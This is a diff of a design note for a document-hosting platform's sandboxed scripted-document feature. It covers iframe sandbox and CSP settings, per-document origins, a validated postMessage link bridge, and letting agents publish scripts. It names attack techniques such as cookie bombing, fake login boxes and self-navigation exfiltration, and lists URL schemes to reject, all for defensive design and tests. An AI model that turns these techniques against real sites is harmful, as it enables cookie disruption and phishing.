@@ -1,6 +1,6 @@
 # Separate content domain (+ per-document origins & scripted documents) — design note
 
-**Status:** **deferred — post-V1 (refreshed 2026-12 for pickup, Round 5: Kyle's decisions).**
+**Status:** **deferred — post-V1 (refreshed 2026-12 for pickup, Round 6: Kyle's decisions).**
 Not built yet; this is the plan of record for when it ships. The motivating
 feature is **scripted (JS) documents**, and **per-document origins on a separate
 registrable content domain (`<docid>.slopcafe.tech`)** are the security and
@@ -107,7 +107,8 @@ record (QL-871).
   eliminates the private/public framing split, and unifies browser storage into
   one partition (§4.2, §8, §10, §14). HTTP CSP `sandbox` stays on `/raw` as
   defense in depth against shell/header drift and non-standard clients (§8).
-- **Scripted sandbox gains `allow-same-origin` (still no popups in v1):**
+- **Scripted sandbox gains `allow-same-origin` (still no `allow-popups`; links
+  routed through viewer):**
   Scripted versions render with `sandbox="allow-scripts allow-same-origin"` in
   **both** the iframe attribute and the defense-in-depth HTTP response CSP
   `sandbox` directive, paired with explicit `worker-src 'none'; child-src
@@ -119,9 +120,53 @@ record (QL-871).
   **only** because `<docid>.slopcafe.tech` is cross-site from the `slopcafe.com`
   embedder (preventing `window.frameElement` / `window.parent` sandbox escape),
   unique to that single document, and holds zero app credentials. Popups remain
-  off in v1, and `SHELL_CSP`'s exact `frame-src https://<docid>.slopcafe.tech`
-  is the **load-bearing control** that prevents framed self-navigation
-  exfiltration (§8, §14).
+  off on scripted frames (`allow-popups` stays omitted), `SHELL_CSP`'s exact
+  `frame-src https://<docid>.slopcafe.tech` remains the **load-bearing control**
+  that prevents framed self-navigation exfiltration (§8, §14), and outbound /
+  cross-document links in scripted documents are routed safely through the
+  `slopcafe.com` viewer via a strictly validated `postMessage` bridge (§9.2).
+- **Any agent may publish scripted documents — operator-only opt-in dropped
+  (decided in Round 6):**
+  Any authenticated agent (via HTTP or MCP, alongside operator writes) may
+  publish a scripted version once rung 3 (`ALLOW_DOCUMENT_SCRIPTS=true`) is
+  enabled. Kyle's posture: *"I'd rather build the best sandbox we can achieve
+  and just let agents rip."* Visibility and publication promotion (`published_ver`,
+  GitHub issue #43) stay strictly operator-only (so an agent still cannot push a
+  scripted version live to anonymous readers on a public document without
+  operator promotion), while the sandbox, viewer chrome, and link bridge carry
+  the trust boundary for every scripted document opened by the operator or
+  readers. Three residual risks are explicitly **accepted and documented**:
+  (1) **cookie-jar nuisance** (`Domain=slopcafe.tech` cookie bombing >128 KB
+  edge header limit from any scripted document — PSL is not a realistic fix for
+  SOLO; `slopcafe.com` login stays intact; mitigated with opportunistic
+  `Clear-Site-Data: "cookies"` below 128 KB, manual `slopcafe.tech` cookie
+  clearing above 128 KB, a staging cookie-bomb test, and a defense-in-depth
+  `Document.prototype.cookie` / `window.cookieStore` freeze prelude);
+  (2) **CPU-burning scripts**, which the browser sandbox cannot cap (bounded to
+  the iframe's single event loop by `worker-src 'none'` and hinted separate via
+  `Origin-Agent-Cluster: ?1`); and
+  (3) **fake UI such as a fake login box**, contained by no network
+  (`connect-src 'none'`, `webrtc 'block'`, `data:`-only `img-src`/`font-src`),
+  no forms (`allow-forms` omitted + `form-action 'none'`), no popups/self-navigation,
+  a **strengthened visible "Scripted document" badge** in the viewer chrome, and
+  the link bridge's host-disclosure notice (§9.1–§9.2, §11.1, §14).
+- **Viewer-routed links for scripted documents, unchanged same-page anchors &
+  optional fragment bridge (decided in Round 6):**
+  Scripted documents have working links without granting `allow-popups`: the
+  document asks the `slopcafe.com` viewer via `postMessage` (`ns: "slopcafe.viewer"`,
+  `v: 1`) to open a URL; the viewer validates exact `event.source` and exact
+  `event.origin === https://<docid>.slopcafe.tech`, allows only `https:` URLs
+  (blocking auth/admin paths on `APP_ORIGIN` and raw `*.slopcafe.tech` URLs),
+  requires a recent user activation (`navigator.userActivation.isActive`),
+  enforces cooldown + sliding-window rate limits, and opens the URL in a new tab
+  with `noopener,noreferrer` — with an optional (recommended default for
+  external hosts) **"Leaving Slopcafe for `<host>`"** notice (§9.2). **Static
+  documents do NOT use this path** — they remain strictly scriptless with native
+  `<a target="_blank" rel="noopener noreferrer">` links (§9.2). Same-page anchor
+  links (`#fragment`, `location.hash`, `scrollIntoView()`) work **unchanged**
+  inside the frame for both static and scripted documents, plus an **optional
+  fragment bridge** mirrors validated fragments between the viewer URL and the
+  frame for shareable deep links (§9.3).
 - **Per-document storage (`localStorage` / `IndexedDB`) with single-partition
   & Safari caveats:** Storage is per origin (`<docid>.slopcafe.tech`), persists
   across versions of the same document, and — because every document opens only
@@ -133,24 +178,17 @@ record (QL-871).
   third-party-cookie-blocked Chrome profiles); Safari treats third-party iframe
   storage as ephemeral across Safari quits, so durable scripted tools should
   include copy/paste JSON export/import. Draft previews at `/d/:id/v/:n` omit
-  `allow-same-origin` by default so drafts cannot corrupt live state, backed by
-  a per-origin `Clear-Site-Data: "storage"` reset lever (§10).
-- **Cookie-free content domain & cookie bombing (`Domain=slopcafe.tech`)
-  accepted residual (decided):** The platform never sets or reads cookies on
-  `slopcafe.tech` (never attach Cloudflare Access). Because the Public Suffix
-  List (PSL) is not a realistic fix for SOLO (≥2-year registration + PSL
-  declines small projects not serving thousands of users) and Cloudflare
-  enforces its 128 KB edge request header limit *before* Transform Rules and
-  Workers run, domain-wide cookie bombing by an `allow-same-origin` script is
-  an **accepted, documented residual risk**, mitigated with automatic
-  opportunistic `Clear-Site-Data: "cookies"` on sub-128 KB `Cookie`-bearing
-  requests, manual `slopcafe.tech` cookie clearing as the guaranteed recovery
-  fallback (`slopcafe.com` login stays intact), a staging cookie-bomb test, and
-  an optional prelude freezing `Document.prototype.cookie` and
-  `window.cookieStore` strictly as **defense in depth** (bypassable via
-  `about:blank` iframes) (§11.1, §14). *(Operator-only scripted opt-in is left
-  unchanged under open decisions below; Kyle is still discussing that point and
-  a later round will revisit it.)*
+  `allow-same-origin` by default so agent-pushed drafts cannot corrupt live
+  state, backed by a per-origin `Clear-Site-Data: "storage"` reset lever (§10).
+- **Cookie-free content domain (decided in Round 5, updated Round 6):** The
+  platform never sets or reads cookies on `slopcafe.tech` (never attach
+  Cloudflare Access). With operator-only scripted opt-in dropped in Round 6,
+  cookie-jar nuisance from any scripted document is explicitly accepted;
+  automatic opportunistic `Clear-Site-Data: "cookies"`, manual `slopcafe.tech`
+  cookie clearing (`slopcafe.com` untouched), a staging cookie-bomb test, and
+  the defense-in-depth `Document.prototype.cookie` / `window.cookieStore` freeze
+  prelude (accident prevention only, bypassable via `about:blank` iframes)
+  remain the active mitigations (§11.1, §14).
 
 ### Codebase audit findings (Rounds 1–2 & Round 5)
 
@@ -247,22 +285,21 @@ record (QL-871).
 
 - **Per-document origins (`<docid>.slopcafe.tech`)** are the plan of record,
   with `sandbox="allow-scripts allow-same-origin"` (in both iframe attribute and
-  defense-in-depth HTTP CSP `sandbox`, no popups in v1) so scripted tools get
-  per-document `localStorage` and `IndexedDB`.
-- **Cookies & cookie bombing (`Domain=slopcafe.tech`) — Round 5 (formerly
-  open decision #1):** The platform never sets or reads cookies on the content
-  domain (no `Set-Cookie`, never Cloudflare Access). Domain-wide cookie bombing
-  (>128 KB edge request header limit; PSL is not a realistic fix for SOLO) is an
-  **accepted, documented residual risk**, paired with automatic opportunistic
-  `Clear-Site-Data: "cookies"` whenever `contentHandler` sees a non-empty
-  `Cookie` header (auto-healing sub-128 KB leaks without touching
+  defense-in-depth HTTP CSP `sandbox`, omitting `allow-popups`) so scripted
+  tools get per-document `localStorage` and `IndexedDB`.
+- **Cookies & cookie bombing (`Domain=slopcafe.tech`) — Round 5, updated Round 6
+  (formerly open decision #1):** The platform never sets or reads cookies on the
+  content domain (no `Set-Cookie`, never Cloudflare Access). Domain-wide cookie
+  bombing (>128 KB edge request header limit; PSL is not a realistic fix for
+  SOLO) from any scripted document is an **accepted, documented residual risk**
+  (operator-only scripted opt-in dropped in Round 6), paired with automatic
+  opportunistic `Clear-Site-Data: "cookies"` whenever `contentHandler` sees a
+  non-empty `Cookie` header (auto-healing sub-128 KB leaks without touching
   `localStorage`/`IndexedDB`), manual `slopcafe.tech` cookie clearing as the
   guaranteed recovery fallback (`slopcafe.com` login stays intact), a staging
-  cookie-bomb test, and an optional prelude freezing `Document.prototype.cookie`
-  and `window.cookieStore` strictly as **defense in depth** (accident
-  prevention only — bypassable via `about:blank` iframes) (§11.1, §14).
-  *(Operator-only scripted opt-in is left unchanged under open decisions below;
-  Kyle is still discussing that point and a later round will revisit it.)*
+  cookie-bomb test, and a defense-in-depth prelude freezing
+  `Document.prototype.cookie` and `window.cookieStore` (accident prevention
+  only — bypassable via `about:blank` iframes) (§11.1, §14).
 - **Framed-only viewer for ALL documents — no standalone mode — Round 5
   (formerly open decision #2):** **ALL** documents (static and scripted, public
   and private, live and historical) open **only** inside the `slopcafe.com`
@@ -287,55 +324,82 @@ record (QL-871).
   `https://slopcafe.com`, Always Use HTTPS (`http://slopcafe.tech` →
   `https://slopcafe.tech` same-host first), zone HSTS `max-age=31536000;
   includeSubDomains; preload`, and submission to **`hstspreload.org`** (§12).
+- **Any agent may publish scripted documents — Round 6 (operator-only scripted
+  opt-in dropped):** Any authenticated agent (via HTTP or MCP, alongside
+  operator writes) may publish scripted versions once `ALLOW_DOCUMENT_SCRIPTS=true`
+  (rung 3) is enabled — *"I'd rather build the best sandbox we can achieve and
+  just let agents rip."* `visibility` and `promote` (`published_ver`, GitHub
+  issue #43) remain operator-only so agents still cannot push scripted drafts
+  live to anonymous open-web readers without promotion. Accepted residual risks:
+  (1) **cookie-jar nuisance from any document**, (2) **CPU-burning scripts**
+  (uncappable by the browser sandbox), and (3) **fake UI such as a fake login
+  box** (contained by no network, no forms, no popups/self-navigation, a
+  **strengthened visible "Scripted document" badge** in the viewer chrome, and
+  the link bridge's host-disclosure notice) (§9.1, §11.1, §14).
+- **Viewer-routed links for scripted documents — Round 6 (`postMessage` bridge;
+  dead-link limitation removed):** Scripted frames keep `allow-popups` OFF;
+  instead, the document asks the `slopcafe.com` viewer via `postMessage`
+  (`ns: "slopcafe.viewer"`, `v: 1`) to open a URL. The viewer validates exact
+  `event.source === iframe.contentWindow` and exact `event.origin ===
+  https://<docid>.slopcafe.tech` (never `"null"`, never `"*"`), allows only
+  `https:` URLs (blocking auth/admin paths on `APP_ORIGIN` and raw
+  `*.slopcafe.tech` URLs), requires recent user activation
+  (`navigator.userActivation.isActive`), enforces cooldown + sliding-window rate
+  limiting, and opens the target in a new tab with `noopener,noreferrer` — with
+  an optional (recommended default for external hosts) **"Leaving Slopcafe for
+  `<host>`"** notice. **Static documents do NOT use this path** (they stay
+  strictly scriptless with native `<a target="_blank" rel="noopener noreferrer">`
+  links) (§9.2).
+- **Same-page anchor links unchanged + optional fragment bridge — Round 6:**
+  Same-page anchor links (`#fragment`, `location.hash`, `scrollIntoView()`,
+  `:target`) work **unchanged** inside the frame for both static and scripted
+  documents. An **optional fragment bridge** mirrors validated fragments between
+  the frame and the viewer's URL (`history.replaceState` hash-only) for
+  shareable deep links, and passes the viewer's initial `#fragment` to the frame
+  on load — validated identically to links (exact `source`/`origin`, strict
+  syntax/length allowlist, recent user activation, rate limiting) (§9.3).
 
 **Remaining open decisions before implementation begins:**
 
 1. **JS & interactive HTML scope:** inline `<script>` only (`script-src
    'unsafe-inline'`, never `'self'`, paired with explicit `worker-src 'none'`)
-   vs `<script type="module">` / CDN imports / `wasm-unsafe-eval`? Admit
-   `<button>`, `<input>`, `<select>`, `<textarea>`, `<canvas>`, `<dialog>`
-   alongside `<script>`? **Recommendation:** keep `on*=` attributes stripped
-   (require `<script>` + `addEventListener`), which also defends
-   `#doc-fallback`'s `innerHTML` path (§11.3). Client-side calculators using
-   `<input>`/`<button>` + `addEventListener` do **not** need `allow-forms` (§9).
-2. **Network, popup & dead-link policy on scripted docs:** keep
-   `connect-src 'none'` (blocks `fetch`/XHR/`WebSocket`/`EventSource`/
-   `sendBeacon`, plus `webrtc 'block'` where supported, `X-DNS-Prefetch-Control:
-   off`, and `'self'` dropped from `img-src`/`font-src` on scripted versions —
-   not "zero exfiltration"; see residual channels in §14) vs host allowlist vs
-   `connect-src https:`? **Locked for v1 popups:** scripted frames omit
-   `allow-popups` and `allow-popups-to-escape-sandbox`, paired with a visible
-   "Scripted document" marker in the shell chrome and
-   `Cross-Origin-Opener-Policy: same-origin` on app-origin HTML (§8–§9).
-   **Consequence requiring explicit acceptance:** because scripted frames have
-   no `allow-popups` *and* `SHELL_CSP`'s exact `frame-src
-   https://<docid>.slopcafe.tech` blocks in-frame navigation to any other
-   origin (including `/s/*` redirects to `slopcafe.com`), **scripted documents
-   have no working clickable links at all in v1** (neither outbound nor
-   cross-document). **Recommendation:** accept dead clickable links in v1
-   scripted tools (self-contained widgets/calculators; display copyable URLs if
-   needed) rather than weakening popup or `frame-src` boundaries.
-3. **Public vs. private rollout & opt-in authority (under discussion for a later
-   round):** enable scripted docs for both private and public documents from day
-   one (locked constraint #2) or stage private-only first? **Current standing
-   requirement while `slopcafe.tech` is off the PSL:** scripted opt-in **must
-   remain operator-only** (like `visibility`/`promote`) — do not relax to
-   agent-declarable while cookie bombing stands. *(Left unchanged from Round 4;
-   Kyle is still discussing this point and a later round will revisit it.)*
+   vs `<script type="module">` / `wasm-unsafe-eval`? Admit `<button>`,
+   `<input>`, `<select>`, `<textarea>`, `<canvas>`, `<dialog>` alongside
+   `<script>`? **Recommendation:** keep `on*=` attributes stripped (require
+   `<script>` + `addEventListener`), which also defends `#doc-fallback`'s
+   `innerHTML` path (§11.3). Client-side calculators using `<input>`/`<button>`
+   + `addEventListener` do **not** need `allow-forms` (§9.1). *(A
+   trusted-libraries allowlist is tracked separately in QL-874 and is out of
+   scope for this pass.)*
+2. **Network policy on scripted docs:** keep `connect-src 'none'` (blocks
+   `fetch`/XHR/`WebSocket`/`EventSource`/`sendBeacon`, plus `webrtc 'block'`
+   where supported, `X-DNS-Prefetch-Control: off`, and `'self'` dropped from
+   `img-src`/`font-src` on scripted versions — not "zero exfiltration"; see
+   residual channels in §14) vs host allowlist vs `connect-src https:`?
+   *(Popups remain locked OFF on scripted frames, and clickable links are now
+   **decided** via the viewer `postMessage` bridge in §9.2 — no dead-link
+   limitation.)*
+3. **Public vs. private rollout staging:** enable scripted rendering for both
+   private and public documents from day one (locked constraint #2; note that
+   GitHub issue #43's `published_ver` already prevents agent-published scripted
+   drafts on public documents from reaching anonymous readers until operator-promoted)
+   or stage private-only first? *(Opt-in authority is **decided** in Round 6:
+   any authenticated agent may publish scripted versions.)*
 4. **Per-version vs. per-document script profile & draft preview isolation:**
    **Recommendation:** store the script profile **per version** on `versions`
    (like `source_format`), derive sandbox/CSP from the served version's profile,
    include it in the identical-write collapse key, treat changing it as a
-   content write (§9), and render `/d/:id/v/:n` **without `allow-same-origin`
-   by default** so unpromoted drafts cannot corrupt the operator's live saved
-   state (§10.1).
+   content write (§9.1), and render `/d/:id/v/:n` **without `allow-same-origin`
+   by default** so unpromoted agent-pushed drafts cannot corrupt the operator's
+   live saved state (§10.1).
 5. **Static documents at rung 2:** **Recommendation:** move **all**
    browser-framed `/raw` bytes (static + scripted) to `<docid>.slopcafe.tech` at
-   rung 2 (keeping static versions opaque-origin and scriptless — uniform
-   framed-only path, seamless static↔scripted promotion, app-origin `/raw`
-   becomes Bearer-only; de-risk PR 2 by shipping with `CONTENT_ORIGIN` unset
-   first), accepting the decided cookie-bombing residual that a `*.slopcafe.tech`
-   cookie bomb would also disrupt static docs until cleared.
+   rung 2 (keeping static versions opaque-origin and scriptless with native
+   `target="_blank"` links — uniform framed-only path, seamless static↔scripted
+   promotion, app-origin `/raw` becomes Bearer-only; de-risk PR 2 by shipping
+   with `CONTENT_ORIGIN` unset first), accepting the decided Round 5/6 residual
+   that cookie-jar nuisance from any scripted document would also disrupt static
+   docs on `*.slopcafe.tech` until `slopcafe.tech` cookies are cleared.
 6. **JS-generated content in `/text`, search, Vectorize & packs:** scripted
    versions whose visible body is constructed by JS will yield empty/sparse
    text from `htmlToMarkdown` (`/text`, FTS5, Vectorize embeddings, context
@@ -346,9 +410,10 @@ record (QL-871).
    preview (never injecting script-bearing HTML into `#doc-fallback`)?
 8. **Relative on-platform links on `<docid>.slopcafe.tech`:** confirm syntactic
    `302` redirects for `/s/*`, `/docs` / `/docs/*`, and any `/d/*` path not
-   ending in `/raw` → `APP_ORIGIN` (recommended for static docs'
+   ending in `/raw` → `APP_ORIGIN` (recommended for static docs' native
    `target="_blank"` links; keeps R2 bytes origin-agnostic while preserving
-   `/d/<id>/v/<n>`, `/manage`, and `/text` links).
+   `/d/<id>/v/<n>`, `/manage`, and `/text` links; scripted docs resolve safe
+   on-platform links directly in the viewer bridge, §9.2).
 
 *(Note: Cloudflare WAF host/path/method filtering and rate-limiting on the
 `slopcafe.tech` zone are a **required PR 2 rollout gate** in §12 to protect the
@@ -501,32 +566,50 @@ shared Worker request budget.)*
    guardrail + `read_document format:"html"` `script_profile` echo), and no-op
    collapse test (profile change writes a new version; identical static re-push
    still collapses).
-4. **PR 4 — Scripted render gate, CSP/sandbox activation, recovery levers &
-   opt-in write doors**
+4. **PR 4 — Scripted render gate, CSP/sandbox activation, viewer link & fragment
+   bridge, recovery levers & agent-open scripted write doors**
    (*Pre-PR-4 gate:* audit the **Flutter mobile app's HTML renderer** — which
    claims `/d/*` and `/s/*` via App Links / Universal Links and fetches `H` via
    Bearer `/s/:slug` & `/d/:id` — before enabling scripted writes, §11.2.)
    (`src/serve-policy.ts`, `src/serve-shell.ts`, `src/serve.ts`,
-   `src/admin-documents.ts`, `src/manage.ts`, `src/login.ts`, `src/authorize.ts`,
-   `src/console.ts`, `src/mcp-tools/*`): rung-3 scripted `RAW_CSP` (explicit
-   `script-src` without `'self'`, explicit `worker-src 'none'; child-src 'none';
-   frame-src 'none'; object-src 'none'; manifest-src 'none'`, explicit
-   `connect-src 'none'`, `webrtc 'block'` where supported, `img-src data:`,
-   `font-src data:`, defense-in-depth HTTP CSP `sandbox allow-scripts
-   allow-same-origin` on live scripted `/raw`, and opaque `sandbox
-   allow-scripts` without `allow-same-origin` by default on `/d/:id/v/:n/raw`)
-   + matching iframe `SANDBOX` derived from the **served version's** profile;
-   optional defense-in-depth prelude freezing `Document.prototype.cookie` and
-   `window.cookieStore` (accident prevention only, not adversarial containment);
-   per-origin "Reset saved state" lever (`Clear-Site-Data: "storage"`); visible
-   "Scripted document" marker in shell chrome (no "Open standalone" link —
-   removed by decision); `Cross-Origin-Opener-Policy: same-origin` on app-origin
-   HTML (`/login`, `/authorize`, `/admin/console/*`, `/d/:id/manage`, shells);
-   and operator-only opt-in write controls (standing requirement per open
-   decision #3, pending a later round's discussion).
-   *Tests:* `test/e2e/scripted-docs.sh` + local browser verification matrix
-   (rung-3 refusal in single-domain mode; static versions unchanged and
-   opaque-origin in multi-origin mode; scripted headers emitting explicit
+   `src/document-write.ts`, `src/admin-documents.ts`, `src/manage.ts`,
+   `src/login.ts`, `src/authorize.ts`, `src/console.ts`, `src/mcp-tools/*`):
+   rung-3 scripted `RAW_CSP` (explicit `script-src` without `'self'`, explicit
+   `worker-src 'none'; child-src 'none'; frame-src 'none'; object-src 'none';
+   manifest-src 'none'`, explicit `connect-src 'none'`, `webrtc 'block'` where
+   supported, `img-src data:`, `font-src data:`, defense-in-depth HTTP CSP
+   `sandbox allow-scripts allow-same-origin` on live scripted `/raw`, and opaque
+   `sandbox allow-scripts` without `allow-same-origin` by default on
+   `/d/:id/v/:n/raw`) + matching iframe `SANDBOX` derived from the **served
+   version's** profile; server-prepended fixed runtime prelude on live scripted
+   `/raw` combining the defense-in-depth `Document.prototype.cookie` /
+   `window.cookieStore` freeze (accident prevention only, not adversarial
+   containment) with the `window.slopcafe` bridge helper + automatic non-`#`
+   `<a>` click forwarder (§9.2–§9.3, §11.1); `/shell.js` (`SHELL_SCRIPT`)
+   **viewer link & optional fragment `postMessage` bridge** (`ns: "slopcafe.viewer"`,
+   `v: 1`, validating exact `event.source === iframe.contentWindow`, exact
+   `event.origin === expectedDocOrigin`, `https:`-only URLs with `APP_ORIGIN`
+   safe-path allowlist and `*.slopcafe.tech` guard, recent user activation
+   `navigator.userActivation.isActive`, cooldown + sliding-window rate limits,
+   `noopener,noreferrer` new-tab open + optional **"Leaving Slopcafe for
+   `<host>`"** notice constructed via `textContent` only, and hash-only
+   `history.replaceState` fragment mirroring); per-origin "Reset saved state"
+   lever (`Clear-Site-Data: "storage"`); **strengthened visible "Scripted
+   document" badge** in shell chrome (visible to all viewers on every scripted
+   shell, including `/` if homepage is ever scripted; no "Open standalone" link);
+   `Cross-Origin-Opener-Policy: same-origin` on app-origin HTML (`/login`,
+   `/authorize`, `/admin/console/*`, `/d/:id/manage`, shells); and **agent +
+   operator scripted write controls** (`script_profile: "static" | "scripted"`
+   on HTTP `POST /d` / `PUT /d/:id` and MCP `publish_document` /
+   `update_document`, rejected when `ALLOW_DOCUMENT_SCRIPTS` is off; `visibility`
+   and `promote` remain operator-only).
+   *Tests:* `test/e2e/scripted-docs.sh` + unit/browser verification matrix
+   (rung-3 refusal in single-domain mode and when `ALLOW_DOCUMENT_SCRIPTS=false`,
+   plus existing scripted docs degrading to static when `ALLOW_DOCUMENT_SCRIPTS`
+   is flipped off; any authenticated agent can publish a scripted version on
+   both HTTP and MCP while anonymous public reads stay pinned to operator-promoted
+   `published_ver`; static versions unchanged, scriptless, and opaque-origin in
+   multi-origin mode using native `target="_blank"` links; scripted headers emitting explicit
    `worker-src`/`child-src`/`frame-src`/`object-src`/`manifest-src 'none'`,
    `Permissions-Policy`, `Origin-Agent-Cluster: ?1`, `Cross-Origin-Resource-Policy:
    same-origin`, `X-DNS-Prefetch-Control: off`, and defense-in-depth HTTP CSP
@@ -544,12 +627,28 @@ shared Worker request budget.)*
    `new Worker(URL.createObjectURL(new Blob(...)))` both fail; a `srcdoc` iframe
    created by script inherits sandbox and CSP; **framed self-navigation
    (`location = "https://example.com/"`) is blocked by the shell's exact
-   `frame-src`**; **the shell (`src/serve-shell.ts` / `SHELL_SCRIPT`) has no
-   `message` event listener** (pinned regression test); **shell attribute vs.
-   HTTP header profile mismatch fails safe to static**; `window.open` popups,
-   modals, form submissions, and `fetch` are all blocked; mixed-profile
-   `published_ver` vs `current_ver` and `/v/:n` rendering; shell "Scripted
-   document" badge; COOP on app-origin HTML; `view_document` safe degradation
+   `frame-src`**; **viewer `postMessage` bridge unit & browser tests** (exact
+   `event.source` and `event.origin` enforcement, rejecting wrong origin /
+   `"null"` / other window; `viewer:hello` & `doc:ready` handshake +
+   `window.slopcafe.capabilities` discovery; `doc:open-link` accepts valid
+   `https:` URLs with user activation, rejects `http:` / `javascript:` / `data:`
+   / `blob:` / `mailto:` / credentials-in-URL / control chars / oversized URLs /
+   `/logout` & `/authorize` & `/admin/*` on `APP_ORIGIN` / raw `*.slopcafe.tech`
+   URLs; rejects missing user activation; enforces cooldown, sliding-window rate
+   limit, and single in-flight notice; opens with `noopener,noreferrer` and
+   renders "Leaving Slopcafe for `<host>`" via `textContent` with Punycode host;
+   plain `<a href="https://…">` and `<a href="/s/other-doc">` work in scripted
+   docs; same-page `#fragment` links and `scrollIntoView()` work natively
+   unchanged in both static and scripted docs; optional fragment bridge mirrors
+   validated `#fragment` via `history.replaceState` hash-only on user activation
+   and delivers initial `#fragment` on load without echo loops, rejecting
+   malformed/oversized/unactivated fragments); `/d/:id/v/:n` opaque preview
+   fails closed on `postMessage` (`origin === "null"`); **shell attribute vs.
+   HTTP header profile mismatch fails safe to static**; `window.open` popups
+   inside the frame, modals, form submissions, and `fetch` are all blocked;
+   mixed-profile `published_ver` vs `current_ver` and `/v/:n` rendering;
+   strengthened shell "Scripted document" badge visible to all viewers; COOP on
+   app-origin HTML; `view_document` safe degradation
    and `read_document format:"html"` `script_profile` echo), plus **staging-only
    verification on real `slopcafe.com` + `*.slopcafe.tech`** (because
    `localhost` is a public suffix where `Domain=localhost` tests pass vacuously,
@@ -565,7 +664,8 @@ shared Worker request budget.)*
    opportunistic `Clear-Site-Data: "cookies"` clears sub-128 KB cookies without
    wiping `localStorage`, recording actual edge error status above 128 KB, and
    verifying manual `slopcafe.tech` cookie clearing recovers without logging out
-   `slopcafe.com`), Chrome 3P-cookie-blocked / Incognito `SecurityError`
+   `slopcafe.com`), Safari cross-origin `postMessage` popup-blocker fallback
+   behavior, Chrome 3P-cookie-blocked / Incognito `SecurityError`
    handling, and Safari framed ephemeral storage behavior.
 5. **PR 5 — Docs, runbooks & status flip** (`docs/security-model.md`,
    `docs/http-api.md` — updating `/raw` notes for multi-origin framed-only vs.
@@ -612,8 +712,9 @@ domain:
 The fix that satisfies both requirements cleanly is **per-document origins on a
 separate registrable content domain**: serve every document from its own stable
 origin, **`https://<docid>.slopcafe.tech`**, derived deterministically from its
-unguessable 128-bit `public_id`. Each scripted document then runs with
-`sandbox="allow-scripts allow-same-origin"` (no popups in v1):
+unguessable 128-bit `public_id`. Each scripted document then runs with `sandbox="allow-scripts
+allow-same-origin"` (omitting `allow-popups`; outbound/cross-document links
+route safely through the `slopcafe.com` viewer via `postMessage`, §9.2):
 
 - **Isolated from `slopcafe.com`:** distinct registrable domain (`.tech` ≠
   `.com`), zero app cookies, zero app DOM access, and cannot touch
@@ -697,36 +798,54 @@ frontend" applies to plane 4 only — never to plane 2's byte path.
    authorization check passes (§6). This keeps "private + scripted" possible
    across the cookie boundary and preserves operator-only historical versions
    even for public documents.
-6. **Scripted versions use `sandbox="allow-scripts allow-same-origin"` (still no
-   popups in v1), enforced in BOTH the iframe attribute and defense-in-depth
+6. **Scripted versions use `sandbox="allow-scripts allow-same-origin"` (no
+   `allow-popups`), enforced in BOTH the iframe attribute and defense-in-depth
    HTTP CSP `sandbox`.** The script profile lives per version on `versions`
    (like `source_format`), and sandbox + `RAW_CSP` are derived from the
-   **served version's** profile (§8–§9). Static versions keep
+   **served version's** profile (§8–§9.1). Static versions keep
    `sandbox="allow-popups allow-popups-to-escape-sandbox"` (opaque origin,
    scriptless) even on `<docid>.slopcafe.tech`.
-7. **The token substitutes for the principal/visibility check only** — never for
+7. **Any authenticated agent may publish scripted documents (Round 6).**
+   Operator-only scripted opt-in is dropped: once `ALLOW_DOCUMENT_SCRIPTS=true`
+   (rung 3) is enabled, any authenticated agent (HTTP or MCP) or operator may
+   publish a scripted version, while `visibility` and `promote`
+   (`published_ver`, GitHub issue #43) stay operator-only. Cookie-jar nuisance
+   from any document, CPU-burning scripts, and fake UI (contained by no network,
+   no forms, a strengthened "Scripted document" badge, and the link bridge's
+   host notice) are explicitly accepted residual risks (§9.1, §11.1, §14).
+8. **Links in scripted documents route through the viewer; same-page anchors
+   stay native with an optional fragment bridge (Round 6).** Scripted documents
+   request external or cross-document URL opens via a strictly validated
+   `postMessage` bridge to `slopcafe.com` (exact `source`/`origin`, `https:`
+   only, recent user activation, rate limiting, `noopener,noreferrer` new tab,
+   optional "Leaving Slopcafe for `<host>`" notice). Static documents do **not**
+   use this path — they stay scriptless with native `<a target="_blank"
+   rel="noopener noreferrer">` links. Same-page anchor links (`#fragment`,
+   `scrollIntoView()`) work unchanged inside the frame for all documents, with
+   an optional viewer↔frame fragment bridge for shareable deep links (§9.2–§9.3).
+9. **The token substitutes for the principal/visibility check only** — never for
    the host-to-path binding (`timingSafeEqual(hostLabel, docOriginLabel(pathId,
    ORIGIN_LABEL_KEY))`), the framed-only gate, the existence/revoked gate, or
    the publication boundary, all of which the content branch still enforces
    (§4, §6, §14). A leaked token cannot cross documents, cannot outlive a
    revoke, and a live-doc token cannot reach an unpromoted version.
-8. **Cookie-free content domain & accepted cookie-bombing residual.** The
-   platform never sets or reads cookies on `slopcafe.tech` (never Cloudflare
-   Access). Domain-wide cookie bombing (>128 KB edge header limit; PSL is not a
-   realistic fix for SOLO) is an accepted, documented residual risk, mitigated
-   with automatic opportunistic `Clear-Site-Data: "cookies"` on sub-128 KB
-   `Cookie`-bearing requests, manual `slopcafe.tech` cookie clearing as the
-   guaranteed fallback, a staging cookie-bomb test, and an optional prelude
-   freezing `Document.prototype.cookie` and `window.cookieStore` strictly as
-   defense in depth (§11.1, §14).
-9. **Proxied bare apex (`slopcafe.tech`) with HSTS preload.** Bare
-   `slopcafe.tech` is proxied (`AAAA @ → 100::`, Workers Route
-   `slopcafe.tech/*`), answers HTTPS with opaque `404` or `302` →
-   `https://slopcafe.com` (never docs or APIs), redirects `http://slopcafe.tech`
-   → `https://slopcafe.tech` on the same host first, sends `Strict-Transport-Security:
-   max-age=31536000; includeSubDomains; preload`, and is submitted to
-   **`hstspreload.org`** so sibling `<docid>.slopcafe.tech` origins are
-   HTTPS-protected on first visit (§12).
+10. **Cookie-free content domain & accepted cookie-bombing residual.** The
+    platform never sets or reads cookies on `slopcafe.tech` (never Cloudflare
+    Access). Domain-wide cookie bombing (>128 KB edge header limit; PSL is not a
+    realistic fix for SOLO) from any scripted document is an accepted,
+    documented residual risk, mitigated with automatic opportunistic
+    `Clear-Site-Data: "cookies"` on sub-128 KB `Cookie`-bearing requests, manual
+    `slopcafe.tech` cookie clearing as the guaranteed fallback, a staging
+    cookie-bomb test, and a defense-in-depth prelude freezing
+    `Document.prototype.cookie` and `window.cookieStore` (§11.1, §14).
+11. **Proxied bare apex (`slopcafe.tech`) with HSTS preload.** Bare
+    `slopcafe.tech` is proxied (`AAAA @ → 100::`, Workers Route
+    `slopcafe.tech/*`), answers HTTPS with opaque `404` or `302` →
+    `https://slopcafe.com` (never docs or APIs), redirects `http://slopcafe.tech`
+    → `https://slopcafe.tech` on the same host first, sends `Strict-Transport-Security:
+    max-age=31536000; includeSubDomains; preload`, and is submitted to
+    **`hstspreload.org`** so sibling `<docid>.slopcafe.tech` origins are
